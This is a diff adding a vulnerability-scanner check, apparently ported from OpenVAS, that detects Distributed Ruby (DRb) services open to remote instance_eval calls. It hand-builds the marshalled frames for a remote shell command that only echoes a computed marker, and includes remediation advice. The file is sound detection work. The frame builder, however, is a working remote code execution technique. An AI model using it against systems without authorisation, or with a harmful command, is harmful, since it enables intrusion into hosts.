@@ -1,0 +1,89 @@
+# Distributed Ruby (dRuby / DRb) unrestricted remote method call (instance_eval)
+#
+# A DRb service running with $SAFE = 0 and no ACL lets any client call methods on its front
+# object, including Object#instance_eval, which evaluates Ruby code.
+#
+# Detection (QoD 97, TCP, usually 8787):
+#   One connection carries the five marshal frames of a DRb call front.instance_eval(code):
+#   the nil reference, the method name, the argument count (1), the argument and a nil block.
+#   The code is a backtick shell command `echo NOCTIS$((a+b))` with random a and b. The reply
+#   must contain NOCTIS<a+b>: the sum exists only if the shell evaluated the expression, so
+#   a service that echoes the request does not match.
+# The command only prints text. A service running with $SAFE >= 1 refuses instance_eval with
+# a SecurityError and is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_drb_47071.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.108010, GPL-2.0-only). The original runs `id` and matches the uid
+# line; this feed prints a computed marker instead, and does not try its second, $SAFE-related
+# request.
+uid: a3bfb786-9609-412d-9786-b10c40bfd049
+name: "Distributed Ruby (DRb) instance_eval remote code execution"
+description: |
+  A Distributed Ruby (dRuby / DRb) service running in $SAFE = 0 mode without an access control
+  list accepts remote method calls on its front object, including Object#instance_eval, so any
+  client that can reach the port can run Ruby code and shell commands.
+
+  This check sends the marshalled call front.instance_eval("`echo NOCTIS$((a+b))`") with random
+  numbers and requires the computed sum in the reply. The command only prints a marker.
+cves: []
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [ruby, drb, druby, rce, intrusive]
+services: [drb]
+ports: [8787]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://ruby-doc.org/stdlib/libdoc/drb/rdoc/DRb.html"
+  # OpenVAS/Greenbone NASL 2016/gb_drb_47071.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      let cmd = "`echo NOCTIS$((" + a + "+" + b + "))`";
+      let n = strlen(cmd);
+      let m = p32be(3) + "040830";
+      m += p32be(23) + "04084922" + "12" + hexstr("instance_eval") + "063a0645" + "46";
+      m += p32be(4) + "04086906";
+      m += p32be(n + 10) + "04084922" + p8(n + 5) + hexstr(cmd) + "063a0645" + "54";
+      m += p32be(3) + "040830";
+      #{ frames: m, marker: "NOCTIS" + (a + b) }
+    store_as: q
+
+  - id: init-drb
+    action: set_var
+    var_name: drb
+    var_value: {connected: false, response_hex: ""}
+
+  - id: call
+    action: tcp_dialogue
+    port: "{{port}}"
+    read_banner: false
+    send_hex: "{{q.frames}}"
+    timeout_secs: 8
+    store_as: drb
+
+  - id: check
+    action: script
+    code: |
+      #{ ok: type_of(drb.response_hex) == "string" && stridx(drb.response_hex, hexstr(q.marker)) >= 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Distributed Ruby (DRb) instance_eval remote code execution"
+        description: "The DRb service evaluated front.instance_eval with a shell command that prints a computed marker, and returned the marker. Any client that can reach the port can run Ruby code and shell commands on the host."
+        remediation: "Do not expose DRb to untrusted networks. Restrict clients with DRb::ACL, bind the service to localhost, or use a transport with authentication (for example a DRb over SSL setup with verified peers)."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "instance_eval of an echo of a computed sum returned {{q.marker}}"
+      stop: true
